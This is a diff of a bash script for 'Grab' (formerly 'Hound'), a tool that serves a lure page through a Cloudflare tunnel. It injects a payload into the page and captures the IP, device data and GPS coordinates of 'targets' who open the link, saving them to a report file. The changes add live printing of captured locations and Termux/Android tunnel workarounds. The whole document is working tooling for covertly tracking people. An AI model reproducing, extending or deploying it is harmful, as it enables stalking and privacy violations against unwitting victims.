@@ -1,5 +1,5 @@
 #!/bin/bash
-# Hound v 0.2
+# Grab v 0.3
 # Powered by TechChip
 # visit https://youtube.com/techchipnet
 
@@ -7,15 +7,15 @@ trap 'printf "\n";stop' 2
 
 banner() {
 clear
-printf '\n       ██   ██  ██████  ██    ██ ███    ██ ██████ \n' 
-printf '       ██   ██ ██    ██ ██    ██ ████   ██ ██   ██ \n'
-printf '       ███████ ██    ██ ██    ██ ██ ██  ██ ██   ██ \n'
-printf '       ██   ██ ██    ██ ██    ██ ██  ██ ██ ██   ██ \n'
-printf '       ██   ██  ██████   ██████  ██   ████ ██████  \n\n'
-printf '\e[1;31m       ▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀\n'                                                                                
-printf " \e[1;93m      Hound Ver 0.2 - by Anil Parashar [TechChip]\e[0m \n"
+printf '\n      ██████    ██████    ████    ██████  \n'
+printf '     ██        ██   ██  ██  ██  ██   ██ \n'
+printf '     ██  ███   ██████   ██████  ██████  \n'
+printf '     ██   ██   ██  ██   ██  ██  ██   ██ \n'
+printf '      ██████   ██   ██  ██  ██  ██████  \n\n'
+printf '\e[1;31m       ▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀▀\n'
+printf " \e[1;93m       Grab Ver 0.3 - by Anil Parashar [TechChip]\e[0m \n"
 printf " \e[1;92m      www.techchip.net | youtube.com/techchipnet \e[0m \n"
-printf "\e[1;90m Hound is a simple and light tool for information gathering and capture GPS coordinates.\e[0m \n"
+printf "\e[1;90m Grab is a simple and light tool for information gathering and capture GPS coordinates.\e[0m \n"
 printf "\n"
 }
 
@@ -54,17 +54,39 @@ checkfound() {
 
 printf "\n"
 printf "\e[1;92m[\e[0m\e[1;77m*\e[0m\e[1;92m] Waiting targets,\e[0m\e[1;77m Press Ctrl + C to exit...\e[0m\n"
+data_seen=0
+loc_seen=0
 while [ true ]; do
-
 
 if [[ -e "ip.txt" ]]; then
 printf "\n\e[1;92m[\e[0m+\e[1;92m] Target opened the link!\n"
 catch_ip
-rm -rf ip.txt
-tail -f -n 110 data.txt
+rm -f ip.txt
+fi
+
+if [[ -e "location.txt" ]]; then
+loc_total=$(wc -l < location.txt)
+if (( loc_total > loc_seen )); then
+tail -n +$((loc_seen + 1)) location.txt | while IFS= read -r loc_line; do
+if [[ $loc_line == GPS:* ]]; then
+printf "\e[1;93m[\e[0m\e[1;92mGPS LOCATION\e[0m\e[1;93m]\e[0m \e[1;92m %s\e[0m\n" "$loc_line"
+else
+printf "\e[1;90m[%s]\e[0m\n" "$loc_line"
+fi
+done
+loc_seen=$loc_total
+fi
+fi
+
+if [[ -e "data.txt" ]]; then
+data_total=$(wc -l < data.txt)
+if (( data_total > data_seen )); then
+tail -n +$((data_seen + 1)) data.txt
+data_seen=$data_total
+fi
 fi
 sleep 0.5
-done 
+done
 }
 
 
@@ -77,10 +99,10 @@ command -v wget > /dev/null 2>&1 || { echo >&2 "I require wget but it's not inst
 printf "\e[1;92m[\e[0m+\e[1;92m] Downloading Cloudflared...\n"
 arch=$(uname -m)
 arch2=$(uname -a | grep -o 'Android' | head -n1)
-if [[ $arch == *'arm'* ]] || [[ $arch2 == *'Android'* ]] ; then
-wget --no-check-certificate https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-arm -O cloudflared > /dev/null 2>&1
-elif [[ "$arch" == *'aarch64'* ]]; then
+if [[ "$arch" == *'aarch64'* || "$arch" == *'arm64'* ]]; then
 wget --no-check-certificate https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-arm64 -O cloudflared > /dev/null 2>&1
+elif [[ $arch == *'arm'* ]] || [[ $arch2 == *'Android'* ]] ; then
+wget --no-check-certificate https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-arm -O cloudflared > /dev/null 2>&1
 elif [[ "$arch" == *'x86_64'* ]]; then
 wget --no-check-certificate https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-amd64 -O cloudflared > /dev/null 2>&1
 else
@@ -92,12 +114,32 @@ printf "\e[1;92m[\e[0m+\e[1;92m] Starting php server...\n"
 php -S 127.0.0.1:3333 > /dev/null 2>&1 & 
 sleep 2
 printf "\e[1;92m[\e[0m+\e[1;92m] Starting cloudflared tunnel...\n"
-rm cf.log > /dev/null 2>&1 &
-./cloudflared tunnel -url 127.0.0.1:3333 --logfile cf.log > /dev/null 2>&1 &
-sleep 10
-link=$(grep -o 'https://[-0-9a-z]*\.trycloudflare.com' "cf.log")
+rm -f cf.log
+
+# Termux/Android usually has no /etc/resolv.conf, so Go binaries like
+# cloudflared fall back to [::1]:53 and DNS lookups fail. proot supplies
+# Termux's resolv.conf and CA certificates without requiring root.
+cf_cmd=(./cloudflared tunnel -url 127.0.0.1:3333 --logfile cf.log)
+if [[ -n "${PREFIX:-}" ]]; then
+export SSL_CERT_FILE="${PREFIX}/etc/tls/cert.pem"
+if [[ ! -r /etc/resolv.conf ]]; then
+if ! command -v proot > /dev/null 2>&1; then
+printf "\e[1;31m[!] /etc/resolv.conf is missing. Install proot first: pkg install -y proot\e[0m\n"
+exit 1
+fi
+cf_cmd=(proot -b "${PREFIX}/etc/resolv.conf:/etc/resolv.conf" ./cloudflared tunnel -url 127.0.0.1:3333 --logfile cf.log)
+fi
+fi
+"${cf_cmd[@]}" > /dev/null 2>&1 &
+
+link=""
+for i in $(seq 1 30); do
+link=$(grep -o 'https://[-0-9a-z]*\.trycloudflare.com' cf.log 2>/dev/null | head -n1)
+[[ -n "$link" ]] && break
+sleep 1
+done
 if [[ -z "$link" ]]; then
-printf "\e[1;31m[!] Direct link is not generating \e[0m\n"
+printf "\e[1;31m[!] Direct link is not generating (see cf.log for details) \e[0m\n"
 exit 1
 else
 printf "\e[1;92m[\e[0m*\e[1;92m] Direct link:\e[0m\e[1;77m %s\e[0m\n" $link
@@ -113,14 +155,18 @@ php -S 127.0.0.1:8080 > /dev/null 2>&1 &
 sleep 2
 checkfound
 }
-hound() {
+grab() {
 if [[ -e data.txt ]]; then
 cat data.txt >> targetreport.txt
-rm -rf data.txt
+rm -f data.txt
 touch data.txt
 fi
+if [[ -e location.txt ]]; then
+cat location.txt >> targetreport.txt
+rm -f location.txt
+fi
 if [[ -e ip.txt ]]; then
-rm -rf ip.txt
+rm -f ip.txt
 fi
 sed -e '/tc_payload/r payload' index_chat.html > index.html
 default_option_server="Y"
@@ -135,6 +181,11 @@ sleep 1
 fi
 }
 
+SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
+if [[ "${1:-}" != "--classic" ]] && command -v python3 > /dev/null 2>&1; then
+exec python3 "$SCRIPT_DIR/grab_tui.py"
+fi
+
 banner
 dependencies
-hound
+grab
